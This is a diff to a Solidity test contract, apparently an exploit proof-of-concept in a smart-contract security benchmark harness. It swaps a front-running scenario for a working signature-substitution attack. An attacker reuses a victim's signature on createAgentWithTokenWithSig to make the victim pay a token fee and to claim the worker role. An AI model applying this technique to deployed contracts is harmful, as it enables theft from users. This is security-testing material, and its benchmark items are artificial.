@@ -1,63 +1,49 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC20.sol";
 
 contract Exploit_225_L09_r1 is ExhibitHarness {
-    uint256 constant PK = 0xA11CE;
-    string constant PROPOSAL = "base64Proposal";
-    string constant URL = "https://app.crestal.network";
-
-    function _sign(bytes32 pid) internal view returns (bytes memory) {
-        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, PROPOSAL, URL);
-        (uint8 v, bytes32 r, bytes32 s) = vm.sign(PK, digest);
-        return abi.encodePacked(r, s, v);
-    }
-
-    function _callData(bytes32 pid, address worker, bytes memory sig) internal view returns (bytes memory) {
-        return abi.encodeWithSignature(
-            "createAgentWithTokenWithSig(bytes32,string,address,string,address,bytes)",
-            pid,
-            PROPOSAL,
-            worker,
-            URL,
-            address(mockToken),
-            sig
-        );
-    }
-
-    function _setup() internal {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), 0);
-    }
-
     function exploit() internal override {
+        address victim = vm.addr(0xA11CE);
+        address attacker = address(0xB0B);
+
+        // Admin setup: enable payment token and set create-agent cost.
+        blueprint.addPaymentAddress(address(mockToken));
+        blueprint.setCreateAgentTokenCost(address(mockToken), 100e18);
+
+        // Victim normal setup: fund and approve the protocol payment token.
+        mockToken.mint(victim, 1000e18);
+        vm.prank(victim);
+        mockToken.approve(address(blueprint), type(uint256).max);
+
+        // Register before any fee moves.
+        _victim(victim);
+        _attacker(attacker);
+        _protocol(address(blueprint));
         _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
         _impact("cond_victim_signature", 1);
 
-        _setup();
+        bytes32 pid = keccak256("victim-project");
+        string memory proposal = "base64proposal";
+        string memory serverURL = "https://server";
 
-        address signer = vm.addr(PK);
-        address attacker = address(0xA77AC);
-        address maliciousWorker = address(0xBEEF);
+        // Victim signs only projectId, proposal, and serverURL.
+        bytes32 digest = blueprint.getRequestDeploymentDigest(pid, proposal, serverURL);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(0xA11CE, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
 
-        bytes32 pidBefore = keccak256("before-project");
-        bytes32 pidVictim = keccak256("victim-project");
+        uint256 beforeBal = mockToken.balanceOf(victim);
 
-        bytes memory dataBefore = _callData(pidBefore, address(0), _sign(pidBefore));
-        vm.startPrank(signer);
-        bool okBefore = _probe("victimCreateAgentWithSig", address(blueprint), dataBefore);
-        vm.stopPrank();
-        assertTrue(okBefore, "legitimate signed create failed before attack");
-
+        // Attacker substitutes privateWorkerAddress and tokenAddress.
         vm.prank(attacker);
-        blueprint.createAgentWithToken(pidVictim, PROPOSAL, maliciousWorker, URL, address(mockToken));
-        assertEq(blueprint.getLatestUserProjectID(attacker), pidVictim, "attacker did not occupy projectId");
+        bytes32 requestID = blueprint.createAgentWithTokenWithSig(
+            pid, proposal, attacker, serverURL, address(mockToken), sig
+        );
 
-        bytes memory dataAfter = _callData(pidVictim, address(0), _sign(pidVictim));
-        vm.startPrank(signer);
-        bool okAfter = _probe("victimCreateAgentWithSig", address(blueprint), dataAfter);
-        vm.stopPrank();
-        assertFalse(okAfter, "victim signed create still succeeded after front-run");
+        assertEq(mockToken.balanceOf(victim), beforeBal - 100e18, "victim did not pay substituted fee");
+        (, address worker) = blueprint.requestDeploymentStatus(requestID);
+        assertEq(worker, attacker, "attacker was not assigned as worker");
     }
 }
